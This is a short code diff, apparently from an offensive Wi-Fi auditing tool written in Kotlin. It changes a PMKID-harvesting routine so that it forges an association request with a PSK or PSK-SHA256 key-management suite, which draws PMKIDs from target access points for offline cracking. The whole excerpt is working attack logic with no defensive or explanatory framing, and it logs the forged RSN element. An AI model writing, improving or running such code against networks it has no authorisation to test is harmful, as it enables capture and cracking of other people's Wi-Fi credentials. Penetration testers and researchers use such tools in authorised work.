@@ -126,9 +126,9 @@ object Campaigns {
         val driver = host.driverOrNull ?: run { host.log("[PMKID] no driver"); return }
         val gate = CampaignGating.pmkid(ap)
         if (!gate.ok) { host.log("[PMKID] ${gate.reason}"); return }
-        // Match wifit3: active PMKID harvest only forces plain PSK (HMAC-SHA1 PMKID).
-        val chosenAkm = AKM_PSK
-        val akmLabel = "PSK"
+        // hcxdumptool prefers AKM=PSK and also supports PSK-SHA256 for active association.
+        val chosenAkm = CampaignGating.PMKID_AKMS.firstOrNull { it in ap.akmSuites } ?: AKM_PSK
+        val akmLabel = if (chosenAkm == AKM_PSK_SHA256) "PSK-SHA256" else "PSK"
         val bssidBytes = strToMac(ap.bssid)
         val rsnIe = forcePskAkm(ap.rsnIe ?: GENERIC_RSN_IE, chosenAkm, ap.pmfCapable) ?: GENERIC_RSN_IE
         host.log("[PMKID] forged Assoc RSN IE (AKM→$akmLabel, pmf_capable=${ap.pmfCapable}): ${rsnIe.hex()}")
